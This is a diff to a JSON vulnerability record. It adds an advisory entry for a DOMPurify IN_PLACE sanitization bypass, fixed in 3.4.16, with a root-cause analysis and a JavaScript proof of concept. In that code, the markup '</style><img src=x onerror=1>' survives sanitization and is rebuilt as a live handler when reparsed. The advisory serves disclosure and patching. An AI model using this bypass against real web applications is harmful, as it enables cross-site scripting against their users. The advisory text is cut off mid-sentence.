@@ -12,6 +12,7 @@
   "published": "2026-10-05T23:43:53Z",
   "modified": "2026-10-13T02:56:32.032824370Z",
   "severity": "LOW",
+  "severity_source": "feed (GHSA-6688-9rhm-gjv2)",
   "cvss": null,
   "kev": false,
   "kev_date_added": null,
@@ -58,6 +59,56 @@
     "name": "OSV.dev / GitHub Advisory Database",
     "url": "https://osv.dev/vulnerability/GHSA-6688-9rhm-gjv2",
     "license": "CC-BY-4.0"
+  },
+  "parts": {
+    "GHSA-6688-9rhm-gjv2": {
+      "osv_id": "GHSA-6688-9rhm-gjv2",
+      "aliases": [
+        "CVE-2026-109345"
+      ],
+      "summary": "DOMPurify: IN_PLACE returns a force-removed rawtext root whose text carries attacker markup — pure HTML reparse executes",
+      "details": "## Environment\n\n- dompurify 3.4.15 (current npm release); reproduced independently on jsdom 30.0.1 and 29.1.1 (Node.js 20.x / 26.x)\n- Config: `DOMPurify.sanitize(node, { IN_PLACE: true })` on a Node input; `SAFE_FOR_XML` at its default (`true`)\n\n## Summary\n\nThe 3.4.9 fix for the IN_PLACE detached-root class added two protections on the IN_PLACE return path: a fail-closed `TypeError` in `_forceRemove` when a node selected for removal cannot be detached, and a `_neutralizeSubtree` pass (`dist/purify.js` line 1336) that strips non-allowlisted **attributes** from removed subtrees.\n\nBoth miss the rawtext **text-content** form. When the force-removed root is a rawtext element (`<style>`), the payload lives in the node's *text*: the node detaches fine (the `TypeError` guard is not reached), `_neutralizeSubtree` strips nothing (there are no attributes), and the IN_PLACE exit returns the detached, never-sanitized `<style>` whose text still carries live markup. Serializing that node and re-parsing it in **plain HTML context** materializes the payload — no foreign-content context required.\n\nThe same Node input sanitized **without** `IN_PLACE` returns an empty result: the only difference is the IN_PLACE return path handing the killed node back.\n\n## Steps to reproduce\n\n```js\nconst { JSDOM } = require('jsdom');\nconst createDOMPurify = require('dompurify');   // 3.4.15\n\nconst window = new JSDOM('').window;\nconst DOMPurify = createDOMPurify(window);\n\nconst styleRoot = window.document.createElement('style');\nstyleRoot.setAttribute('onclick', 'alert(1)');    // attribute payload\nstyleRoot.textContent = '</style><img src=x onerror=1>';  // text payload\nwindow.document.body.appendChild(styleRoot);\n\nconst returned = DOMPurify.sanitize(styleRoot, { IN_PLACE: true });\n\nconsole.log(returned === styleRoot);                       // true (same node)\nconsole.log(styleRoot.parentNode === null);                // true (detached)\nconsole.log(styleRoot.outerHTML);\n// <style></style><img src=x onerror=1></style>\nconsole.log(styleRoot.getAttribute('onclick'));            // null  (attribute neutralized)\nconsole.log(styleRoot.textContent);                        // '</style><img src=x onerror=1>' (text survives)\n\n// plain HTML reparse (no foreign-content context involved):\nconst probe = window.document.createElement('div');\nprobe.innerHTML = returned.outerHTML || styleRoot.outerHTML;\nconsole.log(probe.querySelectorAll('img').length);         // 1\nconsole.log(probe.querySelector('img').getAttribute('onerror')); // \"1\"\n```\n\nObserved on 3.4.15: one node, one call — the `onclick` **attribute** is neutralized while the **text** payload (`</style><img src=x onerror=1>`) survives verbatim; serializing and re-parsing the returned node in plain HTML context materializes the `img` with the live `onerror` handler.\n\nContrast on the same Node input without `IN_PLACE`: `RETURN_DOM: true` → `<body></body>`; `RETURN_DOM_FRAGMENT: true` → 0 children — the payload is fully sanitized away. The only difference is the IN_PLACE return path.\n\nContrast on the removal trigger: `SAFE_FOR_XML: false` → the node is not removed (detached stays false); plain CSS text → not removed. The removal is gated by the mXSS text probes and happens *specifically because* the serialized node would re-open tags on reparse.\n\n## Root cause\n\n`_isUnsafeNode` (`dist/purify.js` 3.4.15, lines 1700–1714) removes nodes whose literal text would re-open tags on reparse — shape (b) in the source comment is \"text-only content that already carries the element's OWN end tag\", detected by the `LITERAL_TEXT_CLOSE` probe (line 385) alongside the `ELEMENT_MARKUP_PROBE` (line 339) rules. `_forceRemove` (line 1122) records the node in `DOMPurify.removed` (`{element}`) and detaches it. The removal is intentional: the upstream comment states these shapes are removed **because the literal serializer emits them verbatim for the HTML parser to re-open**.\n\nThe IN_PLACE exit then hands the force-removed root back to the caller — ",
+      "published": "2026-10-05T23:43:53Z",
+      "modified": "2026-10-13T02:56:32.032824370Z",
+      "severity": "LOW",
+      "severity_source": "feed",
+      "cvss": null,
+      "affected": [
+        {
+          "ecosystem": "npm",
+          "package": "dompurify",
+          "layer": "build-and-tooling",
+          "introduced": [],
+          "fixed": [
+            "3.4.16"
+          ],
+          "last_affected": [],
+          "purl": "pkg:npm/dompurify"
+        }
+      ],
+      "references": [
+        {
+          "type": "WEB",
+          "url": "https://github.com/cure53/DOMPurify/security/advisories/GHSA-6688-9rhm-gjv2"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/cure53/DOMPurify/pull/1636"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/cure53/DOMPurify/commit/b9b9d80f7e401771c2ccaef5f45def7eec8f27d7"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/cure53/DOMPurify"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/cure53/DOMPurify/releases/tag/3.4.16"
+        }
+      ]
+    }
   },
   "first_seen": "2026-11-29T03:44:10.216855+00:00",
   "copy": {
